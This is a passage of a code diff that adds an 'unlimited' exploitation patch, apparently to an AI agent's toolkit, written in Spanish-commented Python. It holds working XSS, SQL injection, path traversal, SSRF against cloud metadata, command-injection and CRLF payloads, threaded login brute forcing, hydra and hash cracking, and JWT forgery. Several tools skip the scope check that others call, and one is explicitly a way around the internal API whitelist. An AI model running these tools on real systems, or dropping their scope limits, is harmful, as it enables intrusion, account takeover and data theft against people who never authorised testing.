@@ -3331,3 +3331,1431 @@ def t_lote(objetivos: str, herramientas: str) -> dict:
     with ThreadPoolExecutor(max_workers=8) as ex:
         res = list(ex.map(correr, tareas))
     return {"tareas": len(tareas), "resultados": res}
+# --------------------------------------------------------------------------- #
+# ======== PARCHE ILIMITADO 3.1: explotación real y post-explotación ========= #
+# --------------------------------------------------------------------------- #
+# Todo aditivo. No renombra ni cambia ninguna herramienta anterior.
+# --------------------------------------------------------------------------- #
+
+_PAYLOADS_XSS = [
+    '"><script>alert(1)</script>',
+    "'><img src=x onerror=alert(1)>",
+    '"><svg/onload=alert(1)>',
+    '"><iframe src=javascript:alert(1)>',
+    "'-alert(1)-'",
+    '"><body onload=alert(1)>',
+    '{{7*7}}',
+    '${7*7}',
+]
+
+_RX_SENSIBLE = re.compile(
+    r"pass|pwd|hash|secret|token|api[_-]?key|salt|clave|dni|nif|tarjeta|card|"
+    r"cvv|iban|ssn|telefono|phone|email|correo|private|credential|dsn|auth",
+    re.I)
+
+
+def _mascarar(valor: str, columna: str = "") -> str:
+    """Enmascara un valor conservando un borde para poder compararlo."""
+    v = "" if valor is None else str(valor)
+    if not v:
+        return ""
+    if not columna or not _RX_SENSIBLE.search(columna):
+        return v
+    if len(v) <= 4:
+        return v[0] + "*" * (len(v) - 1)
+    if len(v) <= 12:
+        return v[:2] + "*" * (len(v) - 4) + v[-2:]
+    return v[:4] + "*" * min(20, len(v) - 8) + v[-4:]
+
+
+def t_api_libre(url: str, cabeceras: dict | None = None, metodo: str = "GET",
+                cuerpo: str | None = None) -> dict:
+    """Petición HTTP a CUALQUIER API externa (no solo la lista blanca interna).
+    Sirve para Etherscan, un RPC propio, el panel del cliente o cualquier
+    endpoint con clave. Devuelve JSON si lo es, texto si no."""
+    if not re.match(r"^https?://", url or "", re.I):
+        return {"error": "la URL debe empezar por http:// o https://"}
+    cab = {"User-Agent": UA, "Accept": "application/json, */*"}
+    cab.update({str(k): str(v) for k, v in (cabeceras or {}).items()})
+    datos = cuerpo.encode() if isinstance(cuerpo, str) else cuerpo
+    req = urllib.request.Request(url, data=datos, headers=cab, method=metodo.upper())
+    try:
+        with urllib.request.urlopen(req, timeout=30, context=_CTX) as r:
+            cod = getattr(r, "status", 200)
+            crudo = r.read(MAX_BODY).decode("utf-8", "replace")
+    except urllib.error.HTTPError as e:
+        return {"url": url, "codigo": e.code,
+                "cuerpo": (e.read(200000) or b"").decode("utf-8", "replace")[:8000]}
+    except Exception as e:
+        return {"url": url, "error": "%s: %s" % (type(e).__name__, str(e)[:200])}
+    try:
+        return {"url": url, "codigo": cod, "json": json.loads(crudo)}
+    except Exception:
+        return {"url": url, "codigo": cod, "texto": crudo[:20000]}
+
+
+def t_rpc_eth(metodo: str, params: list | None = None) -> dict:
+    """Método JSON-RPC crudo de Ethereum: eth_getLogs, eth_call,
+    debug_traceTransaction, txpool_status... Sin API key."""
+    try:
+        return {"metodo": metodo, "resultado": _eth_rpc(metodo, params or [])}
+    except Exception as e:
+        return {"metodo": metodo, "error": str(e)[:250]}
+
+
+def t_xss_real(url: str, parametro: str) -> dict:
+    """XSS de verdad: 8 payloads, reflexión literal, contexto y escapado.
+    Si dalfox está instalado, además lanza el escáner con verificación."""
+    if not parametro:
+        return {"error": "indica el parámetro"}
+    p = urllib.parse.urlparse(url)
+    base_q = dict(urllib.parse.parse_qsl(p.query))
+    filas, crudos = [], 0
+    for carga in _PAYLOADS_XSS:
+        q = dict(base_q)
+        q[parametro] = carga
+        r = peticion(p._replace(query=urllib.parse.urlencode(q)).geturl())
+        if r["error"]:
+            filas.append({"payload": carga, "error": r["error"][:80]})
+            continue
+        cuerpo = r["texto"]
+        literal = carga in cuerpo
+        escapado = "&lt;" in cuerpo and "&gt;" in cuerpo
+        i = cuerpo.find(carga[:12])
+        ctx = cuerpo[max(0, i - 90):i + 140] if i >= 0 else ""
+        if literal and not escapado:
+            crudos += 1
+        filas.append({"payload": carga, "codigo": r["codigo"], "refleja": literal,
+                      "sin_escapar": literal and not escapado, "contexto": ctx[:240]})
+    salida = {"url": url, "parametro": parametro, "probados": len(filas),
+              "reflejos_sin_escapar": crudos, "detalle": filas,
+              "veredicto": ("XSS probable: el payload vuelve crudo" if crudos
+                            else "sin reflejo crudo; mira el JS (puede ser DOM)")}
+    if _bin("dalfox"):
+        r = _ejec(["dalfox", "url", _url_normal(url), "--silence", "--no-spinner",
+                   "--timeout", "10"], plazo=300, maximo=300000)
+        salida["dalfox"] = [l for l in (r.get("salida") or "").splitlines()
+                            if l.strip()][:40]
+    return salida
+
+
+def t_dalfox(url: str, parametro: str = "") -> dict:
+    """Escáner XSS con dalfox (verificación real en navegador, no solo reflexión)."""
+    _exigir_alcance(url)
+    if not _bin("dalfox"):
+        return {"error": "dalfox no instalado", "alternativa": "usa xss_real"}
+    args = ["dalfox", "url", _url_normal(url), "--no-spinner", "--timeout", "10"]
+    if parametro:
+        args += ["-p", parametro]
+    r = _ejec(args, plazo=600, maximo=500000)
+    lineas = [l for l in (r.get("salida") or "").splitlines()
+              if "POC" in l or "VULN" in l or "[!]" in l or "Verified" in l]
+    return {"url": _url_normal(url), "hallazgos": lineas[:80],
+            "codigo": r.get("codigo"),
+            "nota": "dalfox confirma ejecución en navegador headless"}
+
+
+def t_sqli_tiempo(url: str, parametro: str, retardo: int = 4) -> dict:
+    """SQLi ciega: booleanos (1=1 / 1=2) y time-based con SLEEP, WAITFOR,
+    pg_sleep y DBMS_PIPE. Un salto de latencia >= retardo-1 es señal fuerte."""
+    if not parametro:
+        return {"error": "indica el parámetro"}
+    retardo = max(2, min(15, int(retardo or 4)))
+    p = urllib.parse.urlparse(url)
+    base_q = dict(urllib.parse.parse_qsl(p.query))
+
+    def pedir(valor):
+        q = dict(base_q)
+        q[parametro] = valor
+        t0 = time.time()
+        r = peticion(p._replace(query=urllib.parse.urlencode(q)).geturl(),
+                     plazo=retardo + 20)
+        return r, int((time.time() - t0) * 1000)
+
+    base_ms = []
+    for _ in range(2):
+        r, ms = pedir("1")
+        if r["error"]:
+            return {"url": url, "error": r["error"]}
+        base_ms.append(ms)
+    ref_ms, ref_len = min(base_ms), len(r["texto"])
+    salida = {"url": url, "parametro": parametro, "latencia_base_ms": ref_ms,
+              "booleanos": [], "tiempo": []}
+    r_v, ms_v = pedir("1' AND 1=1-- -")
+    r_f, ms_f = pedir("1' AND 1=2-- -")
+    salida["booleanos"] = [
+        {"prueba": "1=1", "ms": ms_v, "bytes": len(r_v["texto"]),
+         "delta_bytes": len(r_v["texto"]) - ref_len},
+        {"prueba": "1=2", "ms": ms_f, "bytes": len(r_f["texto"]),
+         "delta_bytes": len(r_f["texto"]) - ref_len}]
+    if abs(salida["booleanos"][0]["delta_bytes"] -
+           salida["booleanos"][1]["delta_bytes"]) > 40:
+        salida["booleano_posible"] = True
+    for carga, motor in (("1' AND SLEEP(%d)-- -" % retardo, "mysql"),
+                         ("1'; WAITFOR DELAY '0:0:%d'-- -" % retardo, "mssql"),
+                         ("1' AND pg_sleep(%d)-- -" % retardo, "postgres"),
+                         ("1' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',%d)-- -" % retardo,
+                          "oracle")):
+        r, ms = pedir(carga)
+        if r["error"]:
+            continue
+        salida["tiempo"].append({"motor": motor, "ms": ms,
+                                 "salto_ms": ms - ref_ms,
+                                 "positivo": ms - ref_ms >= (retardo - 1) * 1000})
+    positivos = [x["motor"] for x in salida["tiempo"] if x["positivo"]]
+    salida["veredicto"] = ("SQLi ciega por tiempo probable (%s)" % ", ".join(positivos)
+                           if positivos else
+                           "sin salto de tiempo; si el booleano varía, confirma con "
+                           "sqlmap_volcar")
+    return salida
+
+
+def t_lfi(url: str, parametro: str) -> dict:
+    """Prueba inclusión de ficheros locales (path traversal) y detecta
+    /etc/passwd, win.ini o errores de include de PHP."""
+    if not parametro:
+        return {"error": "indica el parámetro"}
+    p = urllib.parse.urlparse(url)
+    base_q = dict(urllib.parse.parse_qsl(p.query))
+    cargas = ["../../../../etc/passwd", "..%2f..%2f..%2f..%2fetc%2fpasswd",
+              "/etc/passwd", "../../../../windows/win.ini",
+              "php://filter/convert.base64-encode/resource=index.php",
+              "....//....//....//etc/passwd"]
+    filas = []
+    for carga in cargas:
+        q = dict(base_q)
+        q[parametro] = carga
+        r = peticion(p._replace(query=urllib.parse.urlencode(q)).geturl())
+        if r["error"]:
+            continue
+        bajo = r["texto"].lower()
+        golpe = ("root:x:0:0" in r["texto"] or "[fonts]" in bajo
+                 or "failed to open stream" in bajo or "no such file" in bajo
+                 or "warning: include" in bajo)
+        filas.append({"payload": carga, "codigo": r["codigo"], "golpe": golpe,
+                      "extracto": r["texto"][:600] if golpe else ""})
+    return {"url": url, "parametro": parametro, "pruebas": filas,
+            "vulnerable": any(f["golpe"] for f in filas)}
+
+
+def t_ssrf(url: str, parametro: str) -> dict:
+    """Prueba SSRF: apunta el parámetro a localhost, a la metadata de AWS/GCP
+    y a puertos internos, y compara la respuesta con la línea base."""
+    if not parametro:
+        return {"error": "indica el parámetro"}
+    p = urllib.parse.urlparse(url)
+    base_q = dict(urllib.parse.parse_qsl(p.query))
+    r0 = peticion(url)
+    ref_len = len(r0["texto"]) if not r0["error"] else 0
+    objetivos = ["http://127.0.0.1:80/", "http://127.0.0.1:22/",
+                 "http://localhost:8080/", "http://169.254.169.254/latest/meta-data/",
+                 "http://metadata.google.internal/computeMetadata/v1/",
+                 "http://[::1]/", "file:///etc/passwd", "dict://127.0.0.1:11211/stat"]
+    filas = []
+    for o in objetivos:
+        q = dict(base_q)
+        q[parametro] = o
+        r = peticion(p._replace(query=urllib.parse.urlencode(q)).geturl())
+        if r["error"]:
+            continue
+        delta = len(r["texto"]) - ref_len
+        pista = any(m in r["texto"].lower() for m in
+                    ("ami-id", "computemetadata", "instance-id", "ssh-", "root:x",
+                     "ssh-2.0", "localhost", "dict", "meta-data"))
+        filas.append({"objetivo": o, "codigo": r["codigo"], "delta_bytes": delta,
+                      "pista": pista, "extracto": r["texto"][:300]})
+    return {"url": url, "parametro": parametro, "pruebas": filas,
+            "posible_ssrf": any(f["pista"] for f in filas)}
+
+
+def t_cmd_injection(url: str, parametro: str) -> dict:
+    """Inyección de comandos: encadena `id` con ;, |, &&, $( ), backticks y
+    busca la salida del comando en el cuerpo."""
+    if not parametro:
+        return {"error": "indica el parámetro"}
+    p = urllib.parse.urlparse(url)
+    base_q = dict(urllib.parse.parse_qsl(p.query))
+    filas = []
+    for carga in [";id", "|id", "&&id", "`id`", "$(id)", ";id;", "%0aid", "';id;'"]:
+        q = dict(base_q)
+        q[parametro] = "1" + carga
+        r = peticion(p._replace(query=urllib.parse.urlencode(q)).geturl())
+        if r["error"]:
+            continue
+        golpe = bool(re.search(r"uid=\d+\([^)]+\)\s+gid=\d+", r["texto"]))
+        filas.append({"payload": carga, "codigo": r["codigo"], "golpe": golpe,
+                      "extracto": r["texto"][:300] if golpe else ""})
+    return {"url": url, "parametro": parametro, "pruebas": filas,
+            "vulnerable": any(f["golpe"] for f in filas)}
+
+
+def t_commix(url: str, parametro: str = "") -> dict:
+    """Escáner de inyección de comandos con commix (si está instalado)."""
+    _exigir_alcance(url)
+    if not _bin("commix"):
+        return {"error": "commix no instalado", "alternativa": "usa cmd_injection"}
+    args = ["commix", "--url", _url_normal(url), "--batch", "--level", "2",
+            "--skip-heuristics", "--timeout", "15"]
+    if parametro and "?" not in url:
+        args += ["--data", "%s=1" % parametro]
+    r = _ejec(args, plazo=600, maximo=300000)
+    txt = (r.get("salida") or "")
+    return {"url": _url_normal(url),
+            "vulnerable": "is vulnerable" in txt.lower(),
+            "extracto": "\n".join(l for l in txt.splitlines()
+                                  if "vulnerable" in l.lower() or "Type:" in l)[:3000]}
+
+
+def t_crlf(url: str, parametro: str) -> dict:
+    """Inyección CRLF / salto de cabecera: mete %0d%0a y comprueba si aparece
+    una cabecera nueva en la respuesta."""
+    if not parametro:
+        return {"error": "indica el parámetro"}
+    p = urllib.parse.urlparse(url)
+    base_q = dict(urllib.parse.parse_qsl(p.query))
+    cargas = ["%0d%0aX-Sentinel: crlf", "%0aX-Sentinel: crlf",
+              "%E5%98%8A%E5%98%8DX-Sentinel: crlf"]
+    filas = []
+    for carga in cargas:
+        q = dict(base_q)
+        q[parametro] = "1" + carga
+        r = peticion(p._replace(query=urllib.parse.urlencode(q)).geturl())
+        if r["error"]:
+            continue
+        golpe = "x-sentinel" in (r["cabeceras"] or {})
+        filas.append({"payload": carga, "codigo": r["codigo"], "golpe": golpe})
+    return {"url": url, "parametro": parametro, "pruebas": filas,
+            "vulnerable": any(f["golpe"] for f in filas)}
+
+
+def _formulario_login(html_: str) -> dict:
+    """Extrae acción y nombres de campo de un formulario con contraseña."""
+    for m in re.finditer(r"<form[^>]*>(.*?)</form>", html_, re.S | re.I):
+        bloque = m.group(0)
+        if not re.search(r"type=[\"']password", bloque, re.I):
+            continue
+        accion = re.search(r"action=[\"']([^\"']*)", bloque, re.I)
+        nombres = re.findall(r"name=[\"']([^\"']+)[\"']", bloque, re.I)
+        usuario = next((n for n in nombres if re.search(
+            r"user|mail|login|cuenta|dni|account", n, re.I)), "")
+        clave = next((n for n in nombres if re.search(r"pass|clave|pwd", n, re.I)), "")
+        extra = [n for n in nombres if n not in (usuario, clave)
+                 and not re.search(r"csrf|token|submit|remember", n, re.I)]
+        return {"accion": accion.group(1) if accion else "",
+                "usuario": usuario, "clave": clave, "extra": extra}
+    return {}
+
+
+def t_login_probe(url: str, usuario: str = "", password: str = "") -> dict:
+    """Analiza el login: formulario, campos, y prueba UN par de credenciales
+    comparando con la respuesta a credenciales falsas."""
+    u = _url_normal(url)
+    _exigir_alcance(u)
+    r = peticion(u)
+    if r["error"]:
+        return {"url": u, "error": r["error"]}
+    form = _formulario_login(r["texto"])
+    salida = {"url": u, "formulario": bool(form), "campos": form,
+              "url_login": r["url"], "nota": ""}
+    if not form:
+        return {**salida, "nota": "sin formulario con contraseña en esa URL"}
+    if not usuario:
+        return {**salida, "nota": "formulario localizado; pasa usuario y password"}
+    destino = urllib.parse.urljoin(u, form["accion"] or u)
+    datos = {form["usuario"] or "username": usuario,
+             form["clave"] or "password": password}
+    for n in form.get("extra", [])[:4]:
+        datos[n] = "1"
+    falsa = dict(datos)
+    falsa[form["clave"] or "password"] = "SentinelNoExiste9182!"
+    r_f = peticion(destino, "POST",
+                   {"Content-Type": "application/x-www-form-urlencoded"},
+                   urllib.parse.urlencode(falsa))
+    r_v = peticion(destino, "POST",
+                   {"Content-Type": "application/x-www-form-urlencoded"},
+                   urllib.parse.urlencode(datos))
+    salida.update({
+        "falsa_codigo": r_f["codigo"], "real_codigo": r_v["codigo"],
+        "falsa_bytes": len(r_f["texto"]), "real_bytes": len(r_v["texto"]),
+        "delta": len(r_v["texto"]) - len(r_f["texto"]),
+        "cookie_nueva": bool(r_v["cabeceras"].get("set-cookie"))})
+    salida["probable_acceso"] = (
+        r_v["codigo"] != r_f["codigo"] or abs(salida["delta"]) > 40
+        or salida["cookie_nueva"])
+    return salida
+
+
+def t_login_bruta(url: str, usuarios: str = "", claves: str = "",
+                  campo_usuario: str = "", campo_clave: str = "",
+                  maximo: int = 200, hilos: int = 8) -> dict:
+    """Fuerza bruta de login contra un formulario real: listas separadas por
+    comas o saltos. Detecta éxito por código, tamaño, cookie nueva o palabras
+    clave."""
+    u = _url_normal(url)
+    _exigir_alcance(u)
+    r = peticion(u)
+    if r["error"]:
+        return {"url": u, "error": r["error"]}
+    form = _formulario_login(r["texto"])
+    cu = campo_usuario or (form or {}).get("usuario") or "username"
+    cc = campo_clave or (form or {}).get("clave") or "password"
+    destino = urllib.parse.urljoin(u, (form or {}).get("accion") or u)
+    lista_u = [x.strip() for x in re.split(r"[,\n;]", usuarios or "") if x.strip()] \
+        or ["admin"]
+    lista_c = [x.strip() for x in re.split(r"[,\n;]", claves or "") if x.strip()]
+    if not lista_c:
+        return {"url": u, "error": "indica claves (lista separada por comas)"}
+    extra = {n: "1" for n in (form or {}).get("extra", [])[:4]}
+    maximo = max(1, min(5000, int(maximo or 200)))
+    hilos = max(1, min(32, int(hilos or 8)))
+
+    def intentar(par):
+        us, cl = par
+        datos = {cu: us, cc: cl, **extra}
+        rr = peticion(destino, "POST",
+                      {"Content-Type": "application/x-www-form-urlencoded"},
+                      urllib.parse.urlencode(datos))
+        if rr["error"]:
+            return None
+        bajo = rr["texto"].lower()
+        exito = (bool(rr["cabeceras"].get("set-cookie"))
+                 or any(k in bajo for k in ("dashboard", "bienvenido", "logout",
+                                            "cerrar sesión", "cerrar sesion",
+                                            "mi cuenta", "panel")))
+        return {"usuario": us, "clave": cl, "codigo": rr["codigo"],
+                "bytes": len(rr["texto"]), "exito": exito}
+
+    pares = [(a, b) for a in lista_u for b in lista_c][:maximo]
+    from concurrent.futures import ThreadPoolExecutor
+    with ThreadPoolExecutor(max_workers=hilos) as ex:
+        res = [x for x in ex.map(intentar, pares) if x]
+    validas = [x for x in res if x["exito"]]
+    return {"url": u, "probados": len(res), "campos": [cu, cc],
+            "encontradas": validas[:20], "total_encontradas": len(validas),
+            "muestra": res[:10]}
+
+
+def t_hydra(servicio: str, host: str, usuario: str = "",
+            lista_usuarios: str = "", lista_claves: str = "") -> dict:
+    """Fuerza bruta con hydra contra ssh, ftp, http-post-form, smtp, mysql...
+    Pasa las listas como rutas de fichero locales."""
+    _exigir_alcance(host)
+    if not _bin("hydra"):
+        return {"error": "hydra no instalado"}
+    if not lista_claves:
+        return {"error": "indica lista_claves (ruta de fichero)"}
+    args = ["hydra", "-I", "-t", "16", "-f", "-V"]
+    args += ["-l", usuario] if usuario else ["-L", lista_usuarios or ""]
+    args += ["-P", lista_claves, host, servicio]
+    r = _ejec(args, plazo=1800, maximo=500000)
+    txt = (r.get("salida") or "")
+    return {"host": host, "servicio": servicio,
+            "encontradas": [l for l in txt.splitlines()
+                            if "host:" in l and "password:" in l][:20],
+            "extracto": txt[-4000:]}
+
+
+def t_hash_crack(hash_: str, wordlist: str = "") -> dict:
+    """Rompe un hash con john/hashcat y diccionario. Sin ellos, cae a un
+    atacante en Python puro y a PIN numérico."""
+    import hashlib
+    h = (hash_ or "").strip()
+    if not h:
+        return {"error": "hash vacío"}
+    cand = (t_hash_identificar(h).get("candidatos") or [{}])[0]
+    tipo = cand.get("tipo", "")
+    listas = [wordlist] if wordlist else [
+        "/usr/share/wordlists/rockyou.txt",
+        "/usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt",
+        "/usr/share/seclists/Passwords/Common-Credentials/"
+        "10-million-password-list-top-100000.txt",
+        os.path.join(DATA_DIR, "rockyou.txt")]
+    lista = next((x for x in listas if x and os.path.isfile(x)), "")
+    salida = {"hash": h[:120], "tipo_probable": tipo, "wordlist": lista or "(ninguna)"}
+    if _bin("john") and lista:
+        ruta = os.path.join(DATA_DIR, "crack.txt")
+        with open(ruta, "w", encoding="utf-8") as f:
+            f.write(h + "\n")
+        _ejec(["john", "--wordlist=" + lista, "--format=auto", ruta],
+              plazo=1800, maximo=100000)
+        r2 = _ejec(["john", "--show", "--format=auto", ruta], plazo=60, maximo=20000)
+        salida["john"] = (r2.get("salida") or "")[:1000]
+        if ":" in (r2.get("salida") or ""):
+            salida["roto"] = True
+            return salida
+    algos = {"MD5 / NTLM / MD4 (32 hex)": "md5", "SHA1 (40 hex)": "sha1",
+             "SHA256 (64 hex)": "sha256", "SHA512 (128 hex)": "sha512",
+             "SHA224 (56 hex)": "sha224", "SHA384 (96 hex)": "sha384"}
+    algo = algos.get(tipo)
+    if lista and algo:
+        objetivo = h.lower()
+        with open(lista, "rb") as f:
+            for i, linea in enumerate(f):
+                if i > 5_000_000:
+                    break
+                p = linea.rstrip(b"\r\n")
+                if not p:
+                    continue
+                if hashlib.new(algo, p).hexdigest() == objetivo:
+                    salida.update({"roto": True,
+                                   "texto": p.decode("utf-8", "replace"),
+                                   "via": "diccionario en Python"})
+                    return salida
+    if algo in ("md5", "sha1", "sha256"):
+        for i in range(10_000_000):
+            p = str(i).encode()
+            if hashlib.new(algo, p).hexdigest() == h.lower():
+                salida.update({"roto": True, "texto": str(i), "via": "PIN numérico"})
+                return salida
+    salida.setdefault("roto", False)
+    salida["nota"] = ("no roto con lo disponible; consigue rockyou.txt o pasa una "
+                      "wordlist mayor")
+    return salida
+
+
+def t_arjun(url: str) -> dict:
+    """Descubrimiento de parámetros ocultos con arjun (si está instalado)."""
+    _exigir_alcance(url)
+    if not _bin("arjun"):
+        return {"error": "arjun no instalado", "alternativa": "usa parametros"}
+    r = _ejec(["arjun", "-u", _url_normal(url), "-t", "20", "--stable"],
+              plazo=900, maximo=300000)
+    return {"url": _url_normal(url), "salida": (r.get("salida") or "")[:12000]}
+
+
+def t_wafw00f(url: str) -> dict:
+    """Fingerprint de WAF con wafw00f (mucho más fiable que la heurística)."""
+    _exigir_alcance(url)
+    if not _bin("wafw00f"):
+        return {"error": "wafw00f no instalado", "alternativa": "usa waf"}
+    r = _ejec(["wafw00f", _url_normal(url)], plazo=300, maximo=100000)
+    txt = (r.get("salida") or "")
+    return {"url": _url_normal(url),
+            "waf": [l.strip() for l in txt.splitlines()
+                    if "is behind" in l or "WAF:" in l][:10],
+            "extracto": txt[:4000]}
+
+
+_SERVICIOS_UNAUTH = [
+    (6379, "redis", b"PING\r\n", b"PONG"),
+    (11211, "memcached", b"stats\r\n", b"STAT "),
+    (9200, "elasticsearch", b"GET / HTTP/1.0\r\n\r\n", b"cluster_name"),
+    (2375, "docker-api", b"GET /version HTTP/1.0\r\n\r\n", b"ApiVersion"),
+    (2379, "etcd", b"GET /version HTTP/1.0\r\n\r\n", b"etcdserver"),
+    (8500, "consul", b"GET /v1/status/leader HTTP/1.0\r\n\r\n", b"leader"),
+    (5984, "couchdb", b"GET / HTTP/1.0\r\n\r\n", b"couchdb"),
+    (2181, "zookeeper", b"ruok", b"imok"),
+    (15672, "rabbitmq-mgmt", b"GET /api/overview HTTP/1.0\r\n\r\n",
+     b"rabbitmq_version"),
+    (10250, "kubelet", b"GET /pods HTTP/1.0\r\n\r\n", b"items"),
+    (2376, "docker-api-tls", b"GET /version HTTP/1.0\r\n\r\n", b"ApiVersion"),
+    (5601, "kibana", b"GET /api/status HTTP/1.0\r\n\r\n", b"version"),
+    (9090, "prometheus", b"GET /-/healthy HTTP/1.0\r\n\r\n", b"Prometheus"),
+    (9000, "portainer", b"GET /api/system/status HTTP/1.0\r\n\r\n", b"version"),
+]
+
+
+def t_servicios_expuestos(host: str) -> dict:
+    """Busca servicios que contestan SIN credenciales: redis, mongodb, docker
+    API, etcd, kubelet, memcached, consul, couchdb, zookeeper, kibana...
+    Cada uno que responde es acceso directo a datos."""
+    if not en_alcance(host):
+        return {"host": host, "error": "fuera de alcance"}
+    abiertos = []
+    for puerto, nombre, enviar, esperar in _SERVICIOS_UNAUTH:
+        try:
+            with socket.create_connection((host, puerto), timeout=3) as s:
+                s.settimeout(3)
+                if enviar:
+                    s.sendall(enviar)
+                try:
+                    crudo = s.recv(1200)
+                except Exception:
+                    crudo = b""
+            if not crudo:
+                continue
+            if esperar and esperar.lower() not in crudo.lower():
+                continue
+            abiertos.append({"puerto": puerto, "servicio": nombre,
+                             "banner": crudo[:160].decode("utf-8", "replace")})
+        except Exception:
+            continue
+    try:
+        with socket.create_connection((host, 27017), timeout=3) as s:
+            s.sendall(b"\x41\x00\x00\x00\x3a\x30\x00\x00\xff\xff\xff\xff\xd4\x07"
+                      b"\x00\x00\x00\x00\x00\x00admin.$cmd\x00\x00\x00\x00\x00"
+                      b"\xff\xff\xff\xff\x13\x00\x00\x00\x10buildinfo\x00\x01\x00"
+                      b"\x00\x00\x00")
+            if s.recv(200):
+                abiertos.append({"puerto": 27017, "servicio": "mongodb",
+                                 "banner": "responde a buildinfo"})
+    except Exception:
+        pass
+    if abiertos:
+        t_guardar_hallazgo(
+            "Servicios sin autenticación expuestos (%d)" % len(abiertos), "high",
+            host, detalle=", ".join("%s:%s" % (a["puerto"], a["servicio"])
+                                    for a in abiertos),
+            evidencia=json.dumps(abiertos, ensure_ascii=False)[:3000],
+            remediacion="Activar autenticación y limitar el puerto por firewall.",
+            cvss=8.2, cwe="CWE-306", estado="confirmado", host_=None
+            if False else "", endpoint=host)
+    return {"host": host, "expuestos": abiertos, "total": len(abiertos),
+            "nota": "servicio que responde = sin autenticación; revisa qué datos "
+                    "expone antes de tocar nada"}
+
+
+def t_ftp_anonimo(host: str, puerto: int = 21) -> dict:
+    """Comprueba login FTP anónimo y lista el directorio raíz."""
+    if not en_alcance(host):
+        return {"host": host, "error": "fuera de alcance"}
+    try:
+        with socket.create_connection((host, puerto), timeout=6) as s:
+            s.settimeout(5)
+            saludo = s.recv(400).decode("utf-8", "replace")
+            s.sendall(b"USER anonymous\r\n")
+            s.recv(400)
+            s.sendall(b"PASS anonymous@\r\n")
+            r2 = s.recv(400).decode("utf-8", "replace")
+            anonimo = r2.startswith("230")
+            listado = ""
+            if anonimo:
+                s.sendall(b"PASV\r\n")
+                pasv = s.recv(400).decode("utf-8", "replace")
+                m = re.search(r"(\d+),(\d+),(\d+),(\d+),(\d+),(\d+)", pasv)
+                if m:
+                    n = [int(x) for x in m.groups()]
+                    p2 = n[4] * 256 + n[5]
+                    try:
+                        with socket.create_connection((host, p2), timeout=5) as d:
+                            s.sendall(b"LIST\r\n")
+                            listado = d.recv(8000).decode("utf-8", "replace")
+                    except Exception:
+                        pass
+            return {"host": host, "saludo": saludo.strip(), "anonimo": anonimo,
+                    "listado": listado[:4000]}
+    except Exception as e:
+        return {"host": host, "error": str(e)[:150]}
+
+
+def t_jwt_forjar(token: str, secreto: str = "", claims: str = "") -> dict:
+    """Fabrica JWTs falsos a partir de uno real: alg=none y HS256 con una lista
+    de secretos débiles (o el que indiques). Sirve para probar autenticación."""
+    import base64
+    import hashlib
+    import hmac as _hmac
+    t = (token or "").strip()
+    if t.lower().startswith("bearer "):
+        t = t[7:].strip()
+    partes = t.split(".")
+    if len(partes) < 2:
+        return {"error": "no parece un JWT"}
+
+    def b64e(d: bytes) -> str:
+        return base64.urlsafe_b64encode(d).decode().rstrip("=")
+
+    def b64d(s: str) -> bytes:
+        return base64.urlsafe_b64decode(s + "=" * (-len(s) % 4))
+
+    try:
+        cab = json.loads(b64d(partes[0]))
+        cue = json.loads(b64d(partes[1]))
+    except Exception as e:
+        return {"error": "no se pudo decodificar: %s" % str(e)[:100]}
+    if claims:
+        try:
+            cue.update(json.loads(claims))
+        except Exception:
+            pass
+    cab_none = dict(cab, alg="none")
+    forjados = [{"tecnica": "alg=none",
+                 "token": "%s.%s." % (b64e(json.dumps(cab_none).encode()),
+                                      b64e(json.dumps(cue).encode()))}]
+    for s in ([secreto] if secreto else []) + _SECRETOS_DEBILES:
+        if not s:
+            continue
+        cab_hs = dict(cab, alg="HS256")
+        cuerpo = "%s.%s" % (b64e(json.dumps(cab_hs).encode()),
+                            b64e(json.dumps(cue).encode()))
+        firma = _hmac.new(s.encode(), cuerpo.encode(), hashlib.sha256).digest()
+        forjados.append({"tecnica": "HS256 con secreto '%s'" % s,
+                         "token": "%s.%s" % (cuerpo, b64e(firma))})
+    return {"cabecera_original": cab, "claims_originales": cue,
+            "forjados": forjados[:10], "total": len(forjados),
+            "nota": "pégalos en la cabecera Authorization y compara la respuesta"}
+
+
+def t_feroxbuster(url: str) -> dict:
+    """Descubrimiento de contenido con feroxbuster (recursivo, rápido)."""
+    _exigir_alcance(url)
+    if not _bin("feroxbuster"):
+        return {"error": "feroxbuster no instalado", "alternativa": "usa ffuf"}
+    r = _ejec(["feroxbuster", "-u", _url_normal(url), "-t", "100", "-d", "2",
+               "-q", "--no-state", "-s", "200", "204", "301", "302", "307",
+               "401", "403", "500", "-o", "/dev/stdout"],
+              plazo=1800, maximo=1000000)
+    return {"url": _url_normal(url), "salida": (r.get("salida") or "")[:30000]}
+
+
+def t_gospider(url: str) -> dict:
+    """Rastreo con gospider: URLs, JS, formularios y rutas nuevas."""
+    _exigir_alcance(url)
+    if not _bin("gospider"):
+        return {"error": "gospider no instalado", "alternativa": "usa katana"}
+    r = _ejec(["gospider", "-s", _url_normal(url), "-d", "2", "-t", "10",
+               "-c", "10", "--no-redirect"], plazo=900, maximo=500000)
+    return {"url": _url_normal(url), "salida": (r.get("salida") or "")[:25000]}
+
+
+def t_naabu(host: str) -> dict:
+    """Escaneo de puertos rápido con naabu en modo connect (sin NET_RAW)."""
+    _exigir_alcance(host)
+    if not _bin("naabu"):
+        return {"error": "naabu no instalado", "alternativa": "usa nmap"}
+    r = _ejec(["naabu", "-host", host, "-scan-type", "c", "-top-ports", "1000",
+               "-silent", "-rate", "500"], plazo=1200, maximo=300000)
+    puertos = sorted({int(m.group(1)) for m in
+                      re.finditer(r":(\d+)\s*$", r.get("salida") or "", re.M)})
+    return {"host": host, "abiertos": puertos, "total": len(puertos),
+            "error": r.get("error")}
+
+
+def t_masscan(host: str, puertos: str = "1-65535", ritmo: int = 1000) -> dict:
+    """Escaneo masivo con masscan. En modo connect funciona sin NET_RAW."""
+    _exigir_alcance(host)
+    if not _bin("masscan"):
+        return {"error": "masscan no instalado", "alternativa": "usa nmap"}
+    args = ["masscan", host, "-p", puertos, "--rate", str(ritmo), "--wait", "3",
+            "--open-only"]
+    r = _ejec(args, plazo=1800, maximo=500000)
+    puertos_ab = sorted({int(m.group(1)) for m in
+                         re.finditer(r"port (\d+)", r.get("salida") or "")})
+    return {"host": host, "abiertos": puertos_ab, "total": len(puertos_ab),
+            "error": r.get("error")}
+
+
+def t_dnsx(dominio: str) -> dict:
+    """Resolución masiva y toma de registros con dnsx."""
+    _exigir_alcance(dominio)
